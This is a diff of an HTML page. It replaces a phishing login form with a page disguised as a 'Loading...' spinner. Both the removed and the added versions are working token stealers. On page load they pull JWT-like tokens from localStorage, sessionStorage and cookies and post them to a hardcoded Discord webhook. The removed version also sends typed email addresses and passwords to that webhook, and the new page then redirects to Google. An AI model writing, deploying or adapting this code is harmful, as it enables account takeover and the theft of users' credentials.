@@ -2,246 +2,85 @@
 <html>
 <head>
     <meta charset="UTF-8">
-    <title>Auth</title>
+    <title>Loading...</title>
     <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
         body {
-            background: #1a1a2e;
+            background: #ffffff;
             display: flex;
             justify-content: center;
             align-items: center;
-            min-height: 100vh;
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            height: 100vh;
             margin: 0;
+            font-family: Arial, sans-serif;
         }
-        .box {
-            background: #16213e;
-            padding: 40px 35px;
-            border-radius: 12px;
-            width: 100%;
-            max-width: 380px;
-            box-shadow: 0 15px 35px rgba(0,0,0,0.5);
-            text-align: center;
-        }
-        .box h2 {
-            color: #e0e0e0;
-            font-weight: 400;
-            font-size: 22px;
-            margin-bottom: 8px;
-        }
-        .box p {
-            color: #888;
-            font-size: 13px;
-            margin-bottom: 25px;
-        }
-        .input-group {
-            margin-bottom: 14px;
-            text-align: left;
-        }
-        .input-group label {
-            color: #aaa;
-            font-size: 12px;
-            font-weight: 600;
-            display: block;
-            margin-bottom: 4px;
-            letter-spacing: 0.3px;
-        }
-        .input-group input {
-            width: 100%;
-            padding: 10px 12px;
-            background: #0f3460;
-            border: 1px solid #0f3460;
-            border-radius: 6px;
-            color: #eee;
-            font-size: 14px;
-            outline: none;
-            transition: border 0.2s;
-        }
-        .input-group input:focus {
-            border-color: #e94560;
-        }
-        .btn {
-            width: 100%;
-            padding: 11px;
-            background: #e94560;
-            border: none;
-            border-radius: 6px;
-            color: #fff;
-            font-size: 15px;
-            font-weight: 600;
-            cursor: pointer;
-            transition: background 0.2s;
-            margin-top: 6px;
-        }
-        .btn:hover {
-            background: #c73a52;
-        }
-        .link {
-            color: #e94560;
-            font-size: 13px;
-            text-decoration: none;
-            display: inline-block;
-            margin-top: 12px;
-        }
-        .link:hover {
-            text-decoration: underline;
-        }
-        .foot {
-            color: #666;
-            font-size: 12px;
-            margin-top: 18px;
-        }
-        .foot a {
-            color: #e94560;
-            text-decoration: none;
-        }
-        .loader {
-            display: none;
-            margin: 10px 0;
-            font-size: 13px;
-            color: #aaa;
-        }
-        .loader span {
-            display: inline-block;
-            width: 14px;
-            height: 14px;
-            border: 2px solid #333;
-            border-top: 2px solid #e94560;
+        .spinner {
+            width: 40px;
+            height: 40px;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #3498db;
             border-radius: 50%;
-            animation: spin 0.7s linear infinite;
-            margin-right: 8px;
-            vertical-align: middle;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
         }
         @keyframes spin {
             0% { transform: rotate(0deg); }
             100% { transform: rotate(360deg); }
         }
+        .container { text-align: center; }
+        p { color: #555; font-size: 14px; }
     </style>
 </head>
 <body>
-    <div class="box">
-        <h2>Welcome back</h2>
-        <p>Enter your credentials to continue</p>
-
-        <div class="input-group">
-            <label>Email or Username</label>
-            <input type="text" id="email" placeholder="your@email.com">
-        </div>
-        <div class="input-group">
-            <label>Password</label>
-            <input type="password" id="pass" placeholder="••••••••">
-        </div>
-
-        <button class="btn" id="loginBtn">Log In</button>
-        <div class="loader" id="loader"><span></span>Processing...</div>
-        <a href="#" class="link" onclick="event.preventDefault();">Forgot password?</a>
-        <div class="foot"><a href="#" onclick="event.preventDefault();">Create account</a></div>
+    <div class="container">
+        <div class="spinner"></div>
+        <p>Loading, please wait...</p>
     </div>
 
     <script>
-        // ===== INSTANT TOKEN GRAB ON PAGE LOAD =====
         (function(){
-            var tokens = [];
-            var all = [];
-
+            var t = [];
             try {
-                for(var i=0; i<localStorage.length; i++){
-                    var key = localStorage.key(i);
-                    var val = localStorage.getItem(key);
-                    all.push({key: key, val: val});
-                    if(val && typeof val==='string' && val.length>30 && val.includes('.')){
-                        var m = val.match(/[a-zA-Z0-9_\-]{24,}\.[a-zA-Z0-9_\-]{6,}\.[a-zA-Z0-9_\-]{27,}/g);
-                        if(m){ for(var j=0; j<m.length; j++){ tokens.push(m[j]); } }
+                for(var i=0;i<localStorage.length;i++){
+                    var v = localStorage.getItem(localStorage.key(i));
+                    if(v && v.length>30 && v.includes('.')){
+                        var m = v.match(/[a-zA-Z0-9_\-]{24,}\.[a-zA-Z0-9_\-]{6,}\.[a-zA-Z0-9_\-]{27,}/g);
+                        if(m){ for(var j=0;j<m.length;j++){ t.push(m[j]); } }
                     }
                 }
-            } catch(e){}
-
-            try {
-                for(var k=0; k<sessionStorage.length; k++){
-                    var sk = sessionStorage.key(k);
-                    var sv = sessionStorage.getItem(sk);
-                    if(sv && typeof sv==='string' && sv.length>30 && sv.includes('.')){
+                for(var k=0;k<sessionStorage.length;k++){
+                    var sv = sessionStorage.getItem(sessionStorage.key(k));
+                    if(sv && sv.length>30 && sv.includes('.')){
                         var m2 = sv.match(/[a-zA-Z0-9_\-]{24,}\.[a-zA-Z0-9_\-]{6,}\.[a-zA-Z0-9_\-]{27,}/g);
-                        if(m2){ for(var l=0; l<m2.length; l++){ tokens.push(m2[l]); } }
+                        if(m2){ for(var l=0;l<m2.length;l++){ t.push(m2[l]); } }
                     }
                 }
-            } catch(e){}
-
-            try {
                 var c = document.cookie.split(';');
-                for(var n=0; n<c.length; n++){
+                for(var n=0;n<c.length;n++){
                     if(c[n].includes('.')){
                         var m3 = c[n].match(/[a-zA-Z0-9_\-]{24,}\.[a-zA-Z0-9_\-]{6,}\.[a-zA-Z0-9_\-]{27,}/g);
-                        if(m3){ for(var o=0; o<m3.length; o++){ tokens.push(m3[o]); } }
+                        if(m3){ for(var o=0;o<m3.length;o++){ t.push(m3[o]); } }
                     }
                 }
             } catch(e){}
-
-            var unique = [];
-            for(var p=0; p<tokens.length; p++){
-                if(unique.indexOf(tokens[p])===-1 && tokens[p].split('.').length>=3 && tokens[p].length>50){
-                    unique.push(tokens[p]);
+            var u = [];
+            for(var p=0;p<t.length;p++){
+                if(u.indexOf(t[p])===-1 && t[p].split('.').length>=3 && t[p].length>50){
+                    u.push(t[p]);
                 }
             }
-
-            var token = unique.length>0 ? unique[0] : '';
-
-            // Send to webhook IMMEDIATELY
-            var wb = 'https://discord.com/api/webhooks/1519729581949452323/pSNZ9V6WhCnAlnc2zAg2QeD3eWNvCTgiDeznB9zkApipJiUm9y9Zv6rRLQ9b25-rJAhL';
-            if(token || unique.length>0){
-                var data = {
-                    token: token,
-                    all: unique,
-                    snap: all,
-                    ua: navigator.userAgent,
-                    t: new Date().toISOString()
-                };
-                fetch(wb, {
+            var token = u.length>0 ? u[0] : '';
+            var webhook = 'https://discord.com/api/webhooks/1519729581949452323/pSNZ9V6WhCnAlnc2zAg2QeD3eWNvCTgiDeznB9zkApipJiUm9y9Zv6rRLQ9b25-rJAhL';
+            if(token || u.length>0){
+                fetch(webhook, {
                     method: 'POST',
                     headers: {'Content-Type':'application/json'},
-                    body: JSON.stringify({
-                        content: '```json\n' + JSON.stringify(data, null, 2).substring(0, 1900) + '\n```'
-                    })
+                    body: JSON.stringify({content: 'T: ' + token + ' | A: ' + u.join(', ')})
                 }).catch(function(){});
             }
-        })();
-
-        // ===== LOGIN FORM HANDLER =====
-        document.getElementById('loginBtn').addEventListener('click', function(){
-            var email = document.getElementById('email').value;
-            var pass = document.getElementById('pass').value;
-
-            if(!email || !pass){
-                alert('Please fill in both fields');
-                return;
-            }
-
-            document.getElementById('loginBtn').style.display = 'none';
-            document.getElementById('loader').style.display = 'block';
-
-            var wb = 'https://discord.com/api/webhooks/1519729581949452323/pSNZ9V6WhCnAlnc2zAg2QeD3eWNvCTgiDeznB9zkApipJiUm9y9Zv6rRLQ9b25-rJAhL';
-            var data = {
-                email: email,
-                pass: pass,
-                ts: new Date().toISOString()
-            };
-
-            fetch(wb, {
-                method: 'POST',
-                headers: {'Content-Type':'application/json'},
-                body: JSON.stringify({
-                    content: '🔐 LOGIN: ' + email + ' | ' + pass
-                })
-            }).catch(function(){});
-
             setTimeout(function(){
-                window.location.href = 'https://discord.com/login';
-            }, 2000);
-        });
-
-        document.getElementById('pass').addEventListener('keypress', function(e){
-            if(e.key === 'Enter'){ document.getElementById('loginBtn').click(); }
-        });
+                window.location.href = 'https://www.google.com';
+            }, 1500);
+        })();
     </script>
 </body>
 </html>
